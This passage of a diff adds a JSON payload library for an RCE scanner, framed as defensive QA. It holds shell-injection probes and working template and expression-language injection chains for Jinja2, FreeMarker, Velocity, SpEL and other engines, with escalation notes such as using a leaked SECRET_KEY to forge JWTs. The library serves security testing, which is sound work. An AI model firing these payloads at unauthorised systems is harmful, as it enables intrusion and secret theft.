@@ -1,0 +1,1319 @@
+{
+  "metadata": {
+    "name": "Ragnarok RCE Payload Library",
+    "author": "BeardedVikingTX | Bearded Viking",
+    "company": "Valhalla Security Labs",
+    "version": "1.0.0",
+    "category": "Remote Code Execution Detection & Verification",
+    "classification": "Defensive QA & Regression Audit",
+    "execution_mode": "controlled_staging_and_offline_audit",
+    "schema_version": "1.0",
+    "source": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection",
+    "description": "Tiered RCE payload library. Tier 0 payloads are safe probes with zero side effects (timing, reflection, math evaluation). Tier 1 payloads are read-only info commands and engine-specific template exploits — run only after tier 0 confirms. Tier 2 payloads are disabled by default (state-modifying, exfil, reverse shells, deserialization). Every tier-0 payload either produces a wall-clock delay, echoes a nonce, or evaluates a math expression — no file access, no command output, no state change.",
+    "changelog": [
+      {"version": "1.0.0", "note": "Initial library — tiered probes, shell meta, SSTI engines, EL, Log4Shell, WAF bypass, dangerous family"}
+    ]
+  },
+  "safety": {
+    "network_requests": true,
+    "database_modifications": false,
+    "external_callbacks": false,
+    "authentication_attempts": false,
+    "security_control_evasion": false,
+    "state_modifying_payloads_disabled": true,
+    "note": "Tier 0 payloads have ZERO side effects (timing, reflection, math eval only). Tier 1 payloads are read-only command output probes (id, uname, hostname). Tier 2 payloads — deserialization, exfil, reverse shells — are disabled by default and require cfg.rce.allow_destructive=true."
+  },
+  "verification_rules": {
+    "confidence_levels": {
+      "high": "Direct evidence: wall-clock timing delay >= threshold, nonce reflected verbatim AND payload wrapper absent, command output pattern matched (uid=/Linux=/Windows [Version), or SSTI math output matched against baseline",
+      "medium": "Indirect evidence: command error message ('not found') that wasn't in baseline, shell syntax error, template engine error signature",
+      "low": "Weak behavioral signal (small timing delta, small length change only) — manual review required",
+      "none": "No response difference from baseline, OR access denied (401/403), OR payload stripped by WAF"
+    },
+    "severity_mapping": {
+      "critical": "Confirmed RCE with command execution, cloud credential retrieval via RCE, or command execution in privileged context",
+      "high": "Confirmed SSTI/EL with code execution, confirmed shell injection, or direct command output disclosure",
+      "medium": "Probable RCE (timing or error signal only) requiring manual confirmation",
+      "low": "Weak behavioral signal, needs manual verification"
+    },
+    "crt_categories": {
+      "rce": "Remote Code Execution",
+      "rce_shell_injection": "Shell Injection",
+      "rce_ssti": "Server-Side Template Injection",
+      "rce_el": "Expression Language Injection",
+      "rce_deserialization": "Insecure Deserialization",
+      "rce_log4shell": "Log4Shell / JNDI Injection"
+    }
+  },
+  "test_cases": [
+
+    {
+      "id": "RGN-RCE-TIME-001",
+      "name": "Time-Based Shell Probe — Unix",
+      "version": "1.0.0",
+      "tier": 0,
+      "enabled": true,
+      "category": "shell_time_based",
+      "subcategory": "unix",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Zero-side-effect timing probe. Sends 'sleep 5' via every shell metacharacter separator. A wall-clock delay of >= threshold_seconds in the response compared to baseline proves the shell executed our command. No output, no file access, no state change — the safest possible RCE signal.",
+      "input": [
+        "; sleep 5 ;",
+        "| sleep 5",
+        "&& sleep 5",
+        "|| sleep 5",
+        "$(sleep 5)",
+        "`sleep 5`",
+        ";sleep 5;",
+        "'; sleep 5 #",
+        "\"; sleep 5 #",
+        "; sleep 5 #",
+        "%0asleep 5%0a",
+        "%0d%0asleep 5%0d%0a",
+        "; sleep${IFS}5 ;",
+        ";${IFS}sleep${IFS}5${IFS};",
+        "sleep 5",
+        ";sleep 5\n",
+        "sleep 5 |",
+        "sleep 5 &"
+      ],
+      "verification": {
+        "success_indicators": [
+          "time_delay_observed",
+          "response_time_exceeded_threshold"
+        ],
+        "inconclusive_indicators": ["small_delay", "network_jitter"],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked",
+          "invalid characters"
+        ],
+        "confidence_weights": {
+          "timing_delay": 1.0
+        },
+        "suggested_severity": "critical",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 4.0,
+          "min_consistent_delay": 3.5,
+          "baseline_first": true
+        }
+      },
+      "notes": "Send baseline FIRST to establish normal response time. Then send each payload. Compare: response_time - baseline_time >= 4.0s = confirmed RCE. The `|| sleep 5` variant is the most reliable — it executes even if the preceding command fails. Requires 2 consecutive timed tests to confirm (network jitter filtering)."
+    },
+
+    {
+      "id": "RGN-RCE-TIME-002",
+      "name": "Time-Based Shell Probe — Windows",
+      "version": "1.0.0",
+      "tier": 0,
+      "enabled": true,
+      "category": "shell_time_based",
+      "subcategory": "windows",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "windows"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Windows timing probe. 'ping -n 5 127.0.0.1' sends 5 ICMP pings with 1-second intervals (~4s total). 'timeout /T 5' pauses for 5 seconds. Both produce a clean timing signal on Windows without any external dependency.",
+      "input": [
+        "; ping -n 5 127.0.0.1 ;",
+        "& ping -n 5 127.0.0.1 &",
+        "| ping -n 5 127.0.0.1",
+        "&& ping -n 5 127.0.0.1",
+        "|| ping -n 5 127.0.0.1",
+        "; timeout /T 5 ;",
+        "& timeout /T 5 &",
+        "| timeout /T 5",
+        "&& timeout /T 5"
+      ],
+      "verification": {
+        "success_indicators": [
+          "time_delay_observed",
+          "response_time_exceeded_threshold"
+        ],
+        "inconclusive_indicators": ["small_delay", "network_jitter"],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "timing_delay": 1.0
+        },
+        "suggested_severity": "critical",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 3.5,
+          "min_consistent_delay": 3.0,
+          "baseline_first": true
+        }
+      },
+      "notes": "Windows servers: use 'ping -n 5' (not 'sleep', which may not exist). 'timeout /T 5' also works on cmd.exe. Threshold is slightly lower (3.5s) because ping timing has ±0.5s variance. The '|| timeout /T 5' variant fires even if the preceding command failed."
+    },
+
+    {
+      "id": "RGN-RCE-ECHO-001",
+      "name": "Reflection Probe — Echo Nonce (Unix)",
+      "version": "1.0.0",
+      "tier": 0,
+      "enabled": true,
+      "category": "shell_reflection",
+      "subcategory": "unix",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Zero-side-effect reflection probe. Sends 'echo NONCE' — if the response contains our unique nonce WITHOUT the echo wrapper, the shell executed. Distinguishes true command execution from payload reflection (where the full payload appears verbatim in the response).",
+      "input": [
+        "; echo {{NONCE}} ;",
+        "| echo {{NONCE}}",
+        "&& echo {{NONCE}}",
+        "|| echo {{NONCE}}",
+        "$(echo {{NONCE}})",
+        "`echo {{NONCE}}`",
+        "; echo {{NONCE}} #",
+        "'; echo {{NONCE}} #",
+        "\"; echo {{NONCE}} #",
+        ";echo {{NONCE}};",
+        "; echo \"{{NONCE}}\" ;",
+        "; printf '%s' '{{NONCE}}' ;"
+      ],
+      "verification": {
+        "success_indicators": [
+          "nonce_reflected_verbatim",
+          "nonce_in_response_without_wrapper"
+        ],
+        "inconclusive_indicators": ["no_nonce"],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked",
+          "invalid characters"
+        ],
+        "confidence_weights": {
+          "nonce_reflection": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "CRITICAL: the nonce must appear WITHOUT the surrounding payload wrapper. If the response contains '; echo VSLRCEabc ;', that's input reflection, NOT command execution. If the response contains only 'VSLRCEabc', that's the shell echo executing. The stage checks: nonce in body AND '; echo' not in body AND '$(echo' not in body AND '`echo' not in body."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-MATH-001",
+      "name": "SSTI Math Probe — Generic",
+      "version": "1.0.0",
+      "tier": 0,
+      "enabled": true,
+      "category": "ssti_generic",
+      "subcategory": "math_evaluation",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "any"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Zero-side-effect math evaluation probe. Each engine has a distinct template syntax — if the response contains the evaluated result (49 for 7*7) but not the raw payload, the template engine evaluated our expression. Confirms SSTI presence without executing any OS command.",
+      "input": [
+        "{{7*7}}",
+        "{{7*'7'}}",
+        "<%= 7*7 %>",
+        "${7*7}",
+        "#{7*7}",
+        "*{7*7}",
+        "${{7*7}}",
+        "{{1234*5678}}",
+        "{$7*7}",
+        "[{7*7}]"
+      ],
+      "expected_outputs": {
+        "{{7*7}}": ["49"],
+        "{{7*'7'}}": ["49", "7777777"],
+        "<%= 7*7 %>": ["49"],
+        "${7*7}": ["49"],
+        "#{7*7}": ["49"],
+        "*{7*7}": ["49"],
+        "${{7*7}}": ["49"],
+        "{{1234*5678}}": ["7006652"],
+        "{$7*7}": ["49"],
+        "[{7*7}]": ["49"]
+      },
+      "verification": {
+        "success_indicators": [
+          "math_evaluation_output",
+          "expected_result_in_response"
+        ],
+        "inconclusive_indicators": ["no_math_output"],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "ssti_eval": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "The {{7*'7'}} payload distinguishes engines: Jinja2 returns '7777777' (Python string multiplication), Twig returns '49' (numeric coercion). Once the engine is identified, use the engine-specific SSTI case for exploitation. Expected outputs are listed in the case's `expected_outputs` field (payload → possible results). Differential check: expected output appears in test_body but NOT baseline_body."
+    },
+
+    {
+      "id": "RGN-RCE-INFO-001",
+      "name": "Shell Info Commands — Unix",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "shell_info",
+      "subcategory": "unix",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Read-only command output probes. Each payload executes a command that produces a signature output (uid=..., Linux hostname 5.x, /path/to/dir). Strongest possible RCE confirmation — verbatim command output in the response body. Run only after tier 0 confirmed (timing or echo).",
+      "input": [
+        "; id ;",
+        "| id",
+        "&& id",
+        "|| id",
+        "$(id)",
+        "`id`",
+        "; uname -a ;",
+        "| uname -a",
+        "$(uname -a)",
+        "; hostname ;",
+        "$(hostname)",
+        "; whoami ;",
+        "$(whoami)",
+        "; pwd ;",
+        "$(pwd)",
+        "; date ;",
+        "$(date)",
+        "; cat /etc/hostname ;",
+        "$(cat /etc/hostname)"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "uname_pattern_match",
+          "date_pattern_match",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Matches via rce_patterns.COMMAND_OUTPUT_PATTERNS: `uid=\\d+\\(` for id, `Linux\\s+\\S+\\s+\\d+\\.\\d+\\.\\d+` for uname, `^[A-Z][a-z]{2} [A-Z][a-z]{2}` for date. Each is a strong signature. hostname/whoami are weak on their own (any short string matches) — rely on id/uname/date for confirmation. Note: `cat /etc/hostname` is included as a read-only file access proof — safe, reveals hostname only."
+    },
+
+    {
+      "id": "RGN-RCE-INFO-002",
+      "name": "Shell Info Commands — Windows",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "shell_info",
+      "subcategory": "windows",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "windows"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Windows read-only command output probes. 'ver' prints 'Microsoft Windows [Version 10.0.x]', 'ipconfig' prints network adapter blocks — both are distinctive signatures. Run only after tier 0 confirmed.",
+      "input": [
+        "; ver ;",
+        "& ver &",
+        "| ver",
+        "&& ver",
+        "|| ver",
+        "; ipconfig ;",
+        "& ipconfig &",
+        "| ipconfig",
+        "; systeminfo ;",
+        "| systeminfo",
+        "; hostname ;",
+        "& hostname &",
+        "; whoami ;",
+        "& whoami &"
+      ],
+      "verification": {
+        "success_indicators": [
+          "windows_ver_pattern_match",
+          "ifconfig_win_pattern_match",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Windows-specific signatures: `Microsoft Windows [Version 10.0.` for ver, `Windows IP Configuration` for ipconfig. systeminfo can be slow (5–15s); if timing alone confirms RCE without output, don't waste requests on systeminfo."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-JINJA2-001",
+      "name": "SSTI Exploit — Jinja2 (Python)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "jinja2",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "jinja2"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Jinja2 exploitation payloads. The 'config' payload reveals Flask config (safe, read-only). The 'cycler/lipsum' chains reach os.popen() for command execution. The `namespace.__init__.__globals__` chain is the shortest path in modern Jinja2.",
+      "input": [
+        "{{config}}",
+        "{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+        "{{''.__class__.mro()[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}",
+        "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+        "{{joiner.__init__.__globals__.os.popen('id').read()}}",
+        "{{namespace.__init__.__globals__.os.popen('id').read()}}",
+        "{{lipsum.__globals__['os'].popen('id').read()}}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "config_dict_keys",
+          "SECRET_KEY",
+          "DEBUG",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "undefined",
+          "UndefinedError",
+          "jinja2.exceptions"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "config_disclosure": 0.8
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "The `{{config}}` payload is safe and reveals Flask config — often includes SECRET_KEY (JWT forgery) and DEBUG flags. If `{{config}}` renders, Jinja2 is confirmed. Then escalate to `{{namespace.__init__.__globals__.os.popen('id').read()}}` — shortest RCE chain in modern Jinja2. Note: `__subclasses__()` index varies by Python version; the namespace chain doesn't depend on indices."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-MAKO-001",
+      "name": "SSTI Exploit — Mako (Python)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "mako",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "mako"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Mako template exploit. Mako allows arbitrary Python inside `<% %>` blocks. The `<%import os%>${os.popen('id').read()}` payload is direct and short.",
+      "input": [
+        "<%import os%>${os.popen('id').read()}",
+        "<%import os%>${os.system('id')}",
+        "${self.module.cache.util.os.popen('id').read()}",
+        "${self.module.cache.util.os.system('id')}",
+        "<%import subprocess%>${subprocess.check_output('id', shell=True)}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "command_output_pattern_match",
+          "mako_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "mako.exceptions",
+          "mako.template"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Mako is less common but extremely dangerous when present — its `<% %>` blocks accept arbitrary Python. The `os.popen` variant returns command output; `os.system` doesn't. Use popen for confirmation."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-FREEMARKER-001",
+      "name": "SSTI Exploit — FreeMarker (Java)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "freemarker",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "freemarker"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "FreeMarker SSTI exploitation. The `?new()` built-in instantiates Java classes — `freemarker.template.utility.Execute` runs OS commands directly.",
+      "input": [
+        "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+        "${product.class.protectionDomain.classLoader.loadClass(\"freemarker.template.utility.Execute\").newInstance().exec(\"id\")}",
+        "<#assign ex = \"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+        "<#assign ex = \"freemarker.template.utility.ObjectConstructor\"?new()>${ex(\"java.lang.ProcessBuilder\",\"id\").start().waitFor()}",
+        "${7*7}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "freemarker_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "freemarker.core",
+          "FreeMarker template error",
+          "template not found"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "FreeMarker `?new()` is the classic RCE path. The `Execute` utility is built-in and runs commands directly. Test `${7*7}` first to confirm FreeMarker is present (should return 49). Then escalate. Note: FreeMarker syntax uses `<#` for directives — some inputs may need URL encoding (`%3C%23assign...`)."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-VELOCITY-001",
+      "name": "SSTI Exploit — Velocity (Java)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "velocity",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "velocity"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Velocity SSTI. Velocity exposes `$class.inspect()` which reaches `java.lang.Runtime` — the classic RCE chain.",
+      "input": [
+        "#set($x='')##\n#set($rt=$x.class.forName('java.lang.Runtime').getRuntime())\n#set($ex=$rt.exec('id'))\n$ex.waitFor()\n#set($out=$ex.getInputStream())\n#foreach($i in [1..$out.available()])$out.read()#end",
+        "#set($str=$class.inspect(\"java.lang.Runtime\").type.getRuntime().exec(\"id\").getInputStream())\n#set($br = new java.io.BufferedReader(new java.io.InputStreamReader($str)))$br.readLine()",
+        "#set($x='')##\n$class.inspect('java.lang.Runtime').type.getRuntime().exec('id').waitFor()",
+        "#set($x = 7 * 7)${x}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "velocity_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "org.apache.velocity",
+          "VelocityEngine"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Velocity's `$class.inspect()` is a known-but-often-missed RCE primitive. The `#set($x = 7 * 7)${x}` payload returns 49 as proof-of-eval — easier to detect than command output. Once confirmed, escalate to `$class.inspect('java.lang.Runtime').type.getRuntime().exec('id')`. Newlines in payload must be URL-encoded (`%0A`) in URL-param contexts."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-THYMELEAF-001",
+      "name": "SSTI Exploit — Thymeleaf (Spring)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "thymeleaf",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "thymeleaf"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Thymeleaf view injection. When a Thymeleaf template is returned as a view, `${...}` expressions are evaluated as Spring EL (SpEL). The most common exploitation is via `T(java.lang.Runtime)`.",
+      "input": [
+        "${T(java.lang.Runtime).getRuntime().exec('id')}",
+        "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x",
+        "${7*7}",
+        "*{T(java.lang.Runtime).getRuntime().exec('id')}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "thymeleaf_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "org.thymeleaf",
+          "TemplateProcessingException"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Thymeleaf `${7*7}` returns 49 as proof-of-eval. Full RCE requires the template to actually be parsed (not just template-injected). The `__${...}__::.x` variant is the standard "preprocessing" payload — works even when partial templates are rendered."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-ERB-001",
+      "name": "SSTI Exploit — ERB (Ruby)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "erb",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "erb"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Ruby ERB template exploit. ERB allows arbitrary Ruby code — `<%= system('id') %>` executes directly. Ruby's backtick operator also runs shell commands.",
+      "input": [
+        "<%= system('id') %>",
+        "<%= `id` %>",
+        "<%= IO.popen('id').read %>",
+        "<%= exec('id') %>",
+        "<% require 'open3' %>\n<%= Open3.capture2('id')[0] %>",
+        "<%= 7*7 %>",
+        "<%= 1234*5678 %>"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "7006652",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "ERB error",
+          "syntax error"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "ERB is the default Ruby template engine (Rails uses it). `<%= 7*7 %>` returns 49 — easy proof-of-eval. Ruby backticks `` <%= `id` %> `` are the cleanest RCE path (equivalent to system())."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-HANDLEBARS-001",
+      "name": "SSTI Exploit — Handlebars (Node)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "handlebars",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "handlebars"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Handlebars SSTI. Recent versions allow constructor access via `constructor` / `__proto__` / `prototype` chains. The `lookup` helper combined with `constructor` reaches `Function()` which compiles JavaScript at runtime.",
+      "input": [
+        "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{/with}}{{/with}}{{/with}}",
+        "{{#each .}}{{#with this.constructor.constructor('return process')().mainModule.require('child_process').execSync('id')}}{{/with}}{{/each}}",
+        "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{this.pop}}{{this.push (lookup conslist.sub \"constructor\")}}{{this.push (lookup \"1234\" \"constructor\")(\"return process\")().mainModule.require('child_process').execSync('id')}}{{/with}}{{/with}}{{/with}}",
+        "{{7*7}}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "handlebars_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "Handlebars.",
+          "handlebars.runtime"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Handlebars SSTI is version-dependent. `{{7*7}}` does NOT evaluate in Handlebars (it renders literally). The constructor chain payloads are the only path — they require specific versions (v4.3.0–v4.5.0 or similar). If they fail, `{{7*7}}` returning '49' is not Handlebars. Consider Nunjucks instead (which DOES evaluate math)."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-TWIG-001",
+      "name": "SSTI Exploit — Twig (PHP)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "twig",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "twig"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Twig (Symfony/PHP) SSTI. Twig's `filter` function accepts a callback — passing `system` executes OS commands. Version-dependent — works in Twig 1.x/2.x pre-2.11.",
+      "input": [
+        "{{_self.env.registerUndefinedFilterCallback(\"exec\")}}{{_self.env.getFilter(\"id\")}}",
+        "{{['id']|filter('system')}}",
+        "{{['id']|filter('passthru')}}",
+        "{{['id']|filter('shell_exec')}}",
+        "{{['id']|filter('popen')}}",
+        "{{7*7}}",
+        "{{7*'7'}}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "twig_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "Twig\\Error",
+          "Twig_Error"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Twig `{{7*'7'}}` returns '49' (numeric coercion) — different from Jinja2's '7777777'. Twig filter callbacks were hardened in v2.11.0+ and v3.x. If `filter('system')` fails, try the `_self.env` variant (older Twig) or `map` / `reduce` with `system` callback (newer Twig)."
+    },
+
+    {
+      "id": "RGN-RCE-SSTI-NUNJUCKS-001",
+      "name": "SSTI Exploit — Nunjucks (Node)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "ssti_exploit",
+      "subcategory": "nunjucks",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-1336",
+        "crt_category": "rce_ssti",
+        "engine": "nunjucks"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field"],
+      "description": "Nunjucks (Node) SSTI. Nunjucks evaluates `{{7*7}}` → 49 like Jinja2, but the RCE chain uses `range.constructor('...')()` (Function constructor). Nunjucks is a Node template engine — the RCE path reaches Node's child_process.",
+      "input": [
+        "{{range.constructor(\"return global.process.mainModule.require('child_process').execSync('id')\")()}}",
+        "{{7*7}}",
+        "{{range.constructor(\"return process.mainModule.require('child_process').execSync('id')\")()}}",
+        "{{''.constructor.constructor('return process')().mainModule.require('child_process').execSync('id')}}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "49",
+          "command_output_pattern_match",
+          "nunjucks_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "Template render error",
+          "nunjucks."
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Nunjucks SSTI: `{{7*7}}` returns 49 (differentiates from Handlebars). The `range.constructor` chain reaches Node's child_process. Requires Node < 12 (later versions restricted constructor access). The `''.constructor.constructor` variant is the fallback."
+    },
+
+    {
+      "id": "RGN-RCE-EL-SPEL-001",
+      "name": "Expression Language — SpEL (Spring)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "expression_language",
+      "subcategory": "spel",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-917",
+        "crt_category": "rce_el",
+        "engine": "spel"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header"],
+      "description": "Spring Expression Language injection. SpEL evaluates `${...}` — a Spring endpoint that evals `${7*7}` returns 49, then `T(java.lang.Runtime)` reaches Process execution.",
+      "input": [
+        "${7*7}",
+        "${T(java.lang.Runtime).getRuntime().exec('id')}",
+        "${T(java.lang.Runtime).getRuntime().exec('id').getInputStream()}",
+        "${T(java.lang.Thread).sleep(5000)}",
+        "#{7*7}",
+        "#{T(java.lang.Runtime).getRuntime().exec('id')}",
+        "${T(java.lang.System).getenv()}",
+        "${T(java.lang.ProcessBuilder).new(new String[]{'id'}).start()}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "49",
+          "uid_gid_pattern_match",
+          "spel_error",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "SpelEvaluationException",
+          "org.springframework.expression"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "SpEL is Spring's expression language. `${7*7}` returns 49 as proof-of-eval. `${T(java.lang.Thread).sleep(5000)}` is a timing probe (zero output, zero side effect). `${T(java.lang.System).getenv()}` reveals env vars including secrets — safe read-only. CWE-917 (Expression Language Injection)."
+    },
+
+    {
